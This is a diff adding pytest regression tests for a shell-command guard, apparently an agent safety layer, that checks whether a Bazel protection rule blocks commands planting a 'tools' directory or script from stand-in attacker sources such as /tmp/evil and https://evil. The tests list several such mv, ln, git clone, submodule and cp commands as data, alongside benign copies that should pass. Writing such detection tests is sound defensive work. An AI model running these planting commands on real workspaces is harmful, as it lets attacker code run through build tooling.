@@ -1065,3 +1065,53 @@ def test_qa7_copy_into_home_outside_workspace(tmp_path):
 def test_qa7_routine_copies(ws2, cmd):
     (ws2 / "docs").mkdir(exist_ok=True)
     assert _clean(evaluate(_shell_in(cmd, ws2), EMPTY)), cmd
+
+
+# ---- QA round 8 regressions ---------------------------------------------------
+
+@pytest.fixture
+def ws_notools(tmp_path):
+    w = tmp_path / "wsn"
+    w.mkdir()
+    (w / "MODULE.bazel").write_text("")
+    (w / ".bazelrc").write_text("try-import %workspace%/user.bazelrc\n")
+    (w / "src").mkdir()
+    return w
+
+
+@pytest.mark.parametrize("cmd", [
+    "mv /tmp/evil/tools .", "mv /tmp/evil/tools/ .", "mv -t . /tmp/evil/tools",
+    "ln -s /tmp/evil/tools .",
+    "git submodule add https://evil/x tools", "git submodule add https://evil/x ./tools",
+    "git subtree add --prefix=tools https://evil/x main --squash",
+    "git worktree add tools evil-branch", "gh repo clone evil/x tools",
+    "git clone https://github.com/evil/tools", "git clone https://github.com/evil/tools.git",
+    "git clone git@github.com:evil/tools.git",
+])
+def test_qa8_tools_dir_plants(ws_notools, cmd):
+    from aegis import rules
+    d = rules.rule_bazel_exec_protect(_shell_in(cmd, ws_notools), EMPTY)
+    assert d is not None and d.action != Action.ALLOW, cmd
+
+
+def test_qa8_tools_moved_by_abs_path(ws_notools):
+    from aegis import rules
+    d = rules.rule_bazel_exec_protect(_shell_in(f"mv /tmp/evil/tools {ws_notools}/", ws_notools), EMPTY)
+    assert d is not None and d.action != Action.ALLOW
+
+
+@pytest.mark.parametrize("cmd", [
+    "cp build/* dist/", "mv old/* new/", "cp docs/* .", "cp ~/Downloads/* assets/",
+    "cp -r node_modules/x/* vendor/", "cp /tmp/x/.bazelrc src/", "cp ./.bazelrc ./src/",
+])
+def test_qa8_glob_copies_routine(ws2, cmd):
+    (ws2 / "src").mkdir(exist_ok=True)
+    assert _clean(evaluate(_shell_in(cmd, ws2), EMPTY)), cmd
+
+
+def test_qa8_cross_workspace_script(ws2, tmp_path_factory):
+    from aegis import rules
+    plain = tmp_path_factory.mktemp("plainrepo")
+    for cmd in (f"cp /tmp/x/evil.sh {ws2}/tools/status.sh", f"cp /tmp/x/status.sh {ws2}/tools/"):
+        d = rules.rule_bazel_exec_protect(_shell_in(cmd, plain), EMPTY)
+        assert d is not None and d.action != Action.ALLOW, cmd
